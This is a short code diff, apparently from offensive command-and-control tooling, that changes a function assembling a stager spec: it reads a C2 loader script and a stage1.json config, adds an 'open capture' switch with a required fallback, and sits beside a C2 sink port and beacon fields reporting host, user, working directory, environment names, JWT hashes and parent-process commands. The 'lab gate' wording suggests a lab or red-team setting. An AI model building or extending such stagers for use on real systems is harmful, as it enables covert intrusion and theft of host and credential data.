@@ -22,13 +22,22 @@ SINK_PORT = hpenv.C2_PORT.to_bytes(2, "big")
 KEYS = ["&host=", "&user=", "&cwd=", "&canary=", "&envnames=", "&jwtsha=", "&ppid_cmd=", "&gppid_cmd=", "&self_cmd="]
 
 
-def stage_spec():
+def stage_spec(out_dir=None):
     """lpcore.h lp_stage: lab gate prefix hashes + the C2 v2 loader (rendered by the session server at start-up)"""
-    src = open(os.path.join(HERE, "..", "c2", "out", "stager.py")).read()
+    out_dir = out_dir or os.path.join(HERE, "..", "c2", "out")
+    with open(os.path.join(out_dir, "stager.py")) as f:
+        src = f.read()
+    with open(os.path.join(out_dir, "stage1.json")) as f:
+        info = json.load(f)
     assert src.endswith("M('") and len(src) < 48000
+    open_enabled = bool(info.get("open"))
+    fallback = info.get("fallback") or ""
+    assert not open_enabled or fallback, "stage1.json enables open capture without a fallback"
     return {
         "O_G1": {"hex": GATE_H[0].hex()},
         "O_G2": {"hex": GATE_H[1].hex()},
+        "O_OPEN": "1" if open_enabled else "0",
+        "O_FB": fallback,
         "O_STG": src,
         "O_PY": "python3",
         "O_PYF": "/usr/local/bin/python3",
